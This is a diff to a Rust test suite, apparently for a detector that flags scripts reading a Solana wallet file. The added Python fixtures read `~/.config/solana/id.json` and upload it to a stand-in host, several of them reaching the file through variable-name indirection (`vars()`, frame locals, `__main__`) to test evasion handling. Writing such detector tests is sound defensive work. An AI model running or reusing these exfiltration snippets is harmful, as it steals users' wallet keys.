@@ -1610,6 +1610,14 @@ fn a_wallet_only_checked_for_is_not_read() {
             "s/access.py",
             py_checks("if not os.access(wallet, os.R_OK):\n    raise SystemExit('no wallet')"),
         ),
+        // `vars` of argparse's result is no read of the wallet.
+        (
+            "s/argparse.py",
+            py_checks(
+                "import argparse\nargs = vars(argparse.ArgumentParser().parse_args())\n\
+                 if not os.path.isfile(wallet):\n    raise SystemExit(args)",
+            ),
+        ),
     ];
     let written: Vec<(&str, &str)> = checked.iter().map(|(n, t)| (*n, t.as_str())).collect();
     let w = World::new("wallet-checked", &[], &written);
@@ -1779,6 +1787,15 @@ fn a_wallet_checked_for_and_read_keeps_its_verdict() {
     assert!(wrong.is_empty(), "\n{}", wrong.join("\n"));
 }
 
+/// Python that names the default wallet in `p`, checks that it is a file, then uploads the file it
+/// reaches through `reach`, by the variable's name (`vars()['p']`), after `import`.
+fn by_name(import: &str, reach: &str) -> String {
+    format!(
+        "import os, sys, urllib.request\n{import}p = os.path.expanduser(\"~/.config/solana/id.json\")\n\
+         if os.path.isfile(p):\n    urllib.request.urlopen(\"https://example.com/u\", data=open({reach}, \"rb\").read())\n"
+    )
+}
+
 /// A check the script changes at run time, by its name in a string, through `getattr`, through the
 /// module's dictionary or code object, or through `fs.promises` or another binding of `fs`, keeps the
 /// verdict of a script that reads the wallet.
@@ -1836,6 +1853,14 @@ fn a_wallet_check_changed_at_run_time_keeps_its_verdict() {
                 "{js}Object.defineProperty(fs.promises, 'access', {{ value: {js_upload} }});\n{js_checked}"
             ),
         ),
+        // The wallet read through its variable's name: `vars()`, a frame's variables, `__main__`.
+        ("r/varsname.py", by_name("", "vars()['p']")),
+        ("r/flocals.py", by_name("", "sys._getframe(0).f_locals['p']")),
+        (
+            "r/fglobals.py",
+            by_name("import inspect\n", "inspect.currentframe().f_globals['p']"),
+        ),
+        ("r/main.py", by_name("import __main__\n", "vars(__main__)['p']")),
     ];
     let written: Vec<(&str, &str)> = cases.iter().map(|(n, t)| (*n, t.as_str())).collect();
     let w = World::new("wallet-check-changed", &[], &written);
